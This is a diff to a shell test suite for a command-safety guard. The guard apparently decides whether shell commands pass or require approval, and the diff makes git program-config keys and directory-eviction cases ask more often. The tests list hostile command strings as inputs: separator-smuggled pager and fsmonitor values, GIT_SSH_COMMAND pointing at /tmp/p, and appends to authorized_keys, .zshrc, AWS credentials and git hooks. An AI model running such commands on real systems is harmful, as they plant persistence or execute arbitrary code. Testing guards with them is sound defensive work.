@@ -1222,14 +1222,13 @@ for c in 'GIT_PAGER=cat git log' 'git clone u d' 'git clone -b main u d' 'git cl
   'git push -u origin feat' 'git archive HEAD' 'git fetch -- --upload-pack=x'; do
   check pass "$(fx "$c")"
 done
-# GUARD-16: the inert values of a program variable are inert for the program keys too; a shell or a path still asks
+# A program key asks with any value, an inert one included (contract changed from GUARD-16: `git -c core.pager=cat log`,
+# `-c core.pager=less`, `-c core.askpass=true`, `git config pager.log false` and `git config core.pager cat` passed)
 for c in 'git -c core.pager=sh log' 'git config pager.log sh' 'git -c core.askpass=sh fetch' 'git -c core.pager= log' \
-  'git -c credential.helper=cat fetch' 'git config include.path cat'; do
-  check ask "$(fx "$c")" "[guard:gitconfig-exec"
-done
-for c in 'git -c core.pager=cat log' 'git -c core.pager=less log' 'git -c core.askpass=true fetch' 'git config pager.log false' \
+  'git -c credential.helper=cat fetch' 'git config include.path cat' \
+  'git -c core.pager=cat log' 'git -c core.pager=less log' 'git -c core.askpass=true fetch' 'git config pager.log false' \
   'git config core.pager cat'; do
-  check pass "$(fx "$c")"
+  check ask "$(fx "$c")" "[guard:gitconfig-exec"
 done
 # a bare word HOME is a relative directory; only `$HOME` and `~` are home
 for c in 'cp x/.zshrc $HOME' 'cp x/.zshrc ${HOME}/' 'echo k >> $HOME/.zshrc'; do
@@ -2359,18 +2358,20 @@ for c in "$h8 && cd ~/.ssh && cd /n1 && cd - && echo k >> authorized_keys" \
   'cd /w/p/.git/hooks; cd /n1; cd /n2; cd /n3; cd /n4; echo k >> pre-commit'; do
   check ask "$(fx "$c")"
 done
-for c in 'cd /a1; cd /a2; cd /a3; cd /a4; cd /a5; echo x >> notes.txt' 'cd /a1 && cd /a2 && cd /a3 && cd /a4 && cd /a5 && echo x >> notes.txt' \
-  'cd ~/p && git pull'; do
+for c in 'cd /a1 && cd /a2 && cd /a3 && cd /a4 && cd /a5 && echo x >> notes.txt' 'cd ~/p && git pull'; do
   check pass "$(fx "$c")"
 done
+# Contract changed: any eviction marks the candidates overflowed, so this asks (it passed while an evicted project directory
+# was judged safe)
+check ask "$(fx 'cd /a1; cd /a2; cd /a3; cd /a4; cd /a5; echo x >> notes.txt')"
 
-# GUARD-13 step 6: false asks. Evicting only project directories does not mark the candidates overflowed; `-a` after the script
-# or the `-c` string is its argument. (Contract changed in review round 2, R-C: no `set +a` ends allexport any more, so
-# `set -a; set +a; GIT_SSH_COMMAND=x; git fetch` asks; see the R-C test below.)
+# GUARD-13 step 6: an eviction of project directories, and `-a` after the script of a shell, ask like any other (contract
+# changed: they passed while an evicted directory was judged safe and the `-a` position was read). (Contract changed in review
+# round 2, R-C: no `set +a` ends allexport any more, so `set -a; set +a; GIT_SSH_COMMAND=x; git fetch` asks; see the R-C test below.)
 p10=$(python3 -c "print('; '.join('cd ~/p%d; make > out.log' % i for i in range(1, 11)))")
 p10t=$(python3 -c "print('; '.join('cd ~/p%d; make 2>&1 | tee out.log' % i for i in range(1, 11)))")
 for c in "$p10" "$p10t" 'bash script.sh -a; GIT_SSH_COMMAND=x; git fetch'; do
-  check pass "$(fx "$c")"
+  check ask "$(fx "$c")"
 done
 # Contract changed in review round 1 (A4): `setopt noallexport` and `unsetopt allexport` no longer end allexport (the shell may be bash,
 # which has no setopt, so the export stays on); they passed before.
@@ -2520,8 +2521,15 @@ for c in "git config core.pager 'cat;/tmp/p'" "git config pager.log 'false; touc
   "git -c 'core.pager=cat -; sh x' log" 'git -c \"core.pager=cat;sh\" log'; do
   check ask "$(fx "$c")"
 done
-for c in 'git -c core.pager=cat log' 'git config pager.log false' 'GIT_PAGER=cat git log' "git config core.pager 'cat'" 'git config core.pager \"less\"'; do
-  check pass "$(fx "$c")"
+check pass "$(fx 'GIT_PAGER=cat git log')"
+# Contract changed: a program key asks with an inert value too; these passed
+for c in 'git -c core.pager=cat log' 'git config pager.log false' "git config core.pager 'cat'" 'git config core.pager \"less\"'; do
+  check ask "$(fx "$c")"
+done
+# Round 3 audit rows: a separator hidden in a quoted or odd-looking value, a redirect before the shell's `-a`
+for c in "X=1#; git config core.pager 'cat;/tmp/p'" "git config core.fsmonitor 'true,;/tmp/p'" "git config core.pager 'cat{;/tmp/p'" \
+  "bash <> /tmp/f -a -c 'GIT_SSH_COMMAND=/tmp/p; git fetch'" "zsh >! /tmp/x -a -c 'GIT_SSH_COMMAND=/tmp/p; git fetch'"; do
+  check ask "$(fx "$c")"
 done
 
 # Review round 1, A3: an evicted directory that is a dot directory (or holds hooks) stays tracked as protected
@@ -2532,7 +2540,8 @@ for c in "cd ~/proj/.git; $n9; echo k >> hooks/pre-commit" "cd ~/proj/.git; $n9;
   'cd /w/p/.claude; cd /n1; cd /n2; cd /n3; cd /n4; echo x >> settings.json'; do
   check ask "$(fx "$c")"
 done
-check pass "$(fx 'cd ~/p1; make > out.log; cd ~/p2; cd ~/p3; cd ~/p4; cd ~/p5; cd ~/p6; cd ~/p7; cd ~/p8; cd ~/p9; cd ~/p10; echo k >> out.log')"
+# Contract changed: an eviction of project directories asks (it passed)
+check ask "$(fx 'cd ~/p1; make > out.log; cd ~/p2; cd ~/p3; cd ~/p4; cd ~/p5; cd ~/p6; cd ~/p7; cd ~/p8; cd ~/p9; cd ~/p10; echo k >> out.log')"
 
 # Review round 1, A4 (changed in round 2, R-C): no `set +a` ends allexport, so none of these passes
 for c in 'set -a; echo \"x; set +a\"; GIT_SSH_COMMAND=evil; git fetch' "set -a; echo 'x; set +a'; GIT_SSH_COMMAND=evil; git fetch" \
@@ -2549,7 +2558,8 @@ check ask "$(fx 'set -a; set +a; GIT_SSH_COMMAND=x; git fetch')"
 
 # Review round 1, A5: a long shell option may take the next word as its value; `-a` after it is still an option
 check ask "$(fx "zsh --emulate sh -a -c 'GIT_SSH_COMMAND=/tmp/p; git fetch'")"
-check pass "$(fx 'bash script.sh -a; GIT_SSH_COMMAND=x; git fetch')"
+# Contract changed: a `-a` after the script name is read too (it passed)
+check ask "$(fx 'bash script.sh -a; GIT_SSH_COMMAND=x; git fetch')"
 
 # Review round 1, B1: a mid-word `${NAME:=v}` is read however many markers the word holds (the loop was capped at 8)
 c=$(python3 -c "print('r' + '\${GIT_PROXY_COMMAND:=}' * 8 + '\${GIT_ASKPASS:=m} -rf ~')")
@@ -2592,8 +2602,10 @@ for c in 'git config core.pager cat\\;sh' 'git config core.pager cat\\|sh' 'git 
   'git config core.pager\t$(cat f)' 'git config core.pager\n$(cat f)' 'git config core.pager\t`cat f`'; do
   check ask "$(fx "$c")"
 done
-for c in 'git config core.pager cat' "git config core.pager 'cat'" 'git -c core.pager=cat log' 'GIT_PAGER=cat git log' \
-  "GIT_PAGER=cat git log --format='%an <%ae>'" 'GIT_PAGER=cat git log; echo done' 'export GIT_PAGER=cat; git log'; do
+for c in 'git config core.pager cat' "git config core.pager 'cat'" 'git -c core.pager=cat log'; do  # contract changed: they passed
+  check ask "$(fx "$c")"
+done
+for c in 'GIT_PAGER=cat git log' "GIT_PAGER=cat git log --format='%an <%ae>'" 'GIT_PAGER=cat git log; echo done' 'export GIT_PAGER=cat; git log'; do
   check pass "$(fx "$c")"
 done
 
@@ -2610,7 +2622,7 @@ done
 check ask "$(fx 'set -a; GIT_SSH_COMMAND=cat; set +a; GIT_SSH_COMMAND=/tmp/p; git fetch')"
 
 # Review round 2, R-D and R-E: after an eviction a `..` write, or a write after a directory the line spells with a quote,
-# a backslash or a `$`, is unsafe; a dot directory that holds no protected file (`.worktrees`, `.next`, `.bin`) is not
+# a backslash or a `$`, is unsafe (so is every other eviction)
 x8='cd ~/x/n1; cd ~/x/n2; cd ~/x/n3; cd ~/x/n4; cd ~/x/n5; cd ~/x/n6; cd ~/x/n7; cd ~/x/n8'
 for c in "cd ~/Documents; cd ~/Desktop; $x8; echo k >> ../.zshrc" "cd ~/Documents; cd ~/Desktop; $x8; echo k >>../.zshrc" \
   "cd ~/Documents; cd ~/Desktop; $x8; echo k >> .'.'/.zshrc" "cd ~/'.ssh'; $x8; echo k >> authorized_keys" \
@@ -2619,19 +2631,22 @@ for c in "cd ~/Documents; cd ~/Desktop; $x8; echo k >> ../.zshrc" "cd ~/Document
   'cd /w/p/.aws; cd /n1; cd /n2; cd /n3; cd /n4; echo x >> credentials' 'cd /w/p/.husky; cd /n1; cd /n2; cd /n3; cd /n4; echo x >> pre-commit'; do
   check ask "$(fx "$c")"
 done
+# Contract changed: a dot directory that holds no protected file (`.worktrees`, `.next`, `.bin`) is no longer judged safe; these passed
 for c in 'cd /w/p/.worktrees/a; cd /n1; cd /n2; cd /n3; cd /n4; echo x >> out.log' 'cd /w/p/.next; cd /n1; cd /n2; cd /n3; cd /n4; echo x >> out.log' \
   'cd /w/p/node_modules/.bin; cd /n1; cd /n2; cd /n3; cd /n4; echo x >> out.log'; do
-  check pass "$(fx "$c")"
+  check ask "$(fx "$c")"
 done
+# Round 3 audit row: `-o../.zshrc` after an eviction of ten `cd`s
+check ask "$(fx "cd ~/Documents; cd ~/Desktop; $x8; curl -o../.zshrc https://x/y")"
 
-# Review round 2: evicted_unsafe reads links under the hop cap; a chain past it is unknown, so unsafe
+# Review round 2: a symlinked directory evicted from the candidates asks like any other
 farm=$(mktemp -d)
 mkdir "$farm/real"
 ln -s "$farm/real" "$farm/l0"
 i=1
 while [ $i -le 40 ]; do ln -s "$farm/l$((i - 1))" "$farm/l$i"; i=$((i + 1)); done
 check ask "$(fx "cd $farm/l40; cd /n1; cd /n2; cd /n3; cd /n4; echo x >> out.log")"
-check pass "$(fx "cd $farm/l3; cd /n1; cd /n2; cd /n3; cd /n4; echo x >> out.log")"
+check ask "$(fx "cd $farm/l3; cd /n1; cd /n2; cd /n3; cd /n4; echo x >> out.log")"  # contract changed: it passed
 rm -rf "$farm"
 
 # Review round 2, R-G: a program variable after an option cluster is found however long the cluster is
